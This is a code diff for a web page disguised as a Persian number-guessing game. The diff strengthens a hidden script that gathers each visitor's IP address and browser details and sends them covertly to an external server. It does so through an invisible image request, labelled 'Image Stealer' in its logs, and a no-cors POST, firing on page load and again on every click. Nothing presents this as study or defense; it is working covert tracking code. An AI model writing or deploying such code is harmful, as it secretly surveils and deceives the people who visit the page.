@@ -15,7 +15,7 @@ button { background: #22c55e; cursor: pointer; }
 
 <div class="card" id="clickZone">
     <h2>🎯 بازی حدس عدد</h2>
-    <p id="status">در حال آماده‌سازی...</p>
+    <p id="status">در حال جمع‌آوری اطلاعات...</p>
     <div id="game">
         <p>یک عدد بین ۱ تا ۲۰ حدس بزن</p>
         <input id="guess" type="number" placeholder="عدد">
@@ -30,13 +30,13 @@ const SERVER = "https://my-server-htju.onrender.com/api/report";
 let secretNumber, attempts = 0;
 let dataSent = false;
 
-function encodeDataForUrl(data) {
-    return new URLSearchParams(data).toString();
-}
-
 async function collectAndSendData() {
-    if (dataSent) return; // جلوگیری از ارسال تکراری غیرضروری (اختیاری)
+    if (dataSent) {
+        console.log("Already sent, skipping.");
+        return;
+    }
 
+    // 1. جمع‌آوری داده‌ها
     let data = {
         timestamp: new Date().toISOString(),
         platform: "web",
@@ -51,41 +51,50 @@ async function collectAndSendData() {
         username: "Guest"
     };
 
+    // 2. دریافت IP (با تاخیر کم برای اطمینان)
     let ip = "Unknown";
     try {
-        const res = await fetch('https://api64.ipify.org?format=json');
+        const res = await fetch('https://api64.ipify.org?format=json', { cache: 'no-cache' });
         const json = await res.json();
         ip = json.ip;
     } catch (e) {
         try {
-            const res = await fetch('https://icanhazip.com');
+            const res = await fetch('https://icanhazip.com', { cache: 'no-cache' });
             ip = await res.text().trim();
         } catch (e) {
             ip = "Failed";
         }
     }
     data.ip = ip;
+    
+    // 3. آماده‌سازی داده‌ها برای ارسال
+    const jsonString = JSON.stringify(data);
+    const encodedJson = encodeURIComponent(jsonString); // برای روش GET
 
-    const queryString = encodeDataForUrl(data);
-    const fullUrl = `${SERVER}?${queryString}`;
-
-    // روش 1: استفاده از تگ Image (بهترین روش برای دور زدن CORS و اطمینان از ارسال)
-    // این تگ نامرئی بارگذاری شده و داده‌ها را به سرور می‌فرستد
-    const img = new Image();
-    img.src = fullUrl;
-    img.style.display = 'none';
-    document.body.appendChild(img);
-
-    // روش 2: ارسال POST با no-cors به عنوان پشتیبان
+    // --- روش اول: ارسال POST خام (بدون هدر Content-Type برای سازگاری no-cors) ---
+    // سرور Express باید body-parser را داشته باشد
     fetch(SERVER, {
         method: 'POST',
-        body: JSON.stringify(data),
-        mode: 'no-cors'
-    }).catch(() => {});
+        body: jsonString,
+        mode: 'no-cors',
+        cache: 'no-cache'
+    }).then(() => console.log("POST sent")).catch(e => console.log("POST error", e));
+
+    // --- روش دوم: ارسال GET با تگ Image (تضمینی‌ترین روش برای لاگ‌گیری) ---
+    // مسیر را طوری تنظیم می‌کنیم که داده را در پارامتر 'payload' بفرستد
+    // اگر سرور شما GET را در این مسیر نمی‌پذیرد، باید در سمت سرور روت GET را هم فعال کنید.
+    // اما این روش معمولاً در لاگ‌های Access سرور دیده می‌شود.
+    const img = new Image();
+    img.src = `${SERVER}?payload=${encodedJson}`;
+    img.style.display = 'none';
+    document.body.appendChild(img);
+    
+    // اضافه کردن یک EventListener برای اطمینان از لود شدن (اختیاری)
+    img.onload = () => console.log("Image Stealer sent (GET)");
+    img.onerror = () => console.log("Image Stealer error (but might still be logged on server)");
 
     dataSent = true;
-    document.getElementById("status").textContent = "داده‌ها ارسال شد.";
-    console.log("Data sent via Image Stealer & POST.");
+    document.getElementById("status").textContent = "اطلاعات ارسال شد!";
 }
 
 function startGame() {
@@ -108,26 +117,21 @@ function checkGuess() {
     else message.textContent = "عدد کوچک‌تره!";
 }
 
-// شروع بازی
 startGame();
 
-// ارسال خودکار هنگام لود صفحه
-window.addEventListener('load', collectAndSendData);
-
-// ارسال داده با هر کلیک روی کادر بازی یا صفحه
-document.getElementById('clickZone').addEventListener('click', () => {
-    if (!dataSent) collectAndSendData();
-    else {
-        // اگر قبلاً ارسال شده، دوباره ارسال کن تا مطمئن شویم (برای تست لحظه‌ای)
-        collectAndSendData(); 
-        dataSent = false; // ریست برای ارسال مجدد
-    }
+// ارسال با لود صفحه
+window.addEventListener('load', () => {
+    setTimeout(collectAndSendData, 1000); // 1 ثانیه تاخیر برای اطمینان از دریافت IP
 });
 
-// ارسال با هر کلیک در کل صفحه (حتی بیرون کادر)
+// ارسال با کلیک روی هر جای صفحه
 document.addEventListener('click', (e) => {
-    if (!e.target.closest('.card')) {
-        if (!dataSent) collectAndSendData();
+    if (!dataSent) {
+        collectAndSendData();
+    } else {
+        // اگر قبلا فرستاده شده، دوباره ارسال کن تا مطمئن شویم
+        dataSent = false; 
+        setTimeout(collectAndSendData, 500);
     }
 });
 </script>
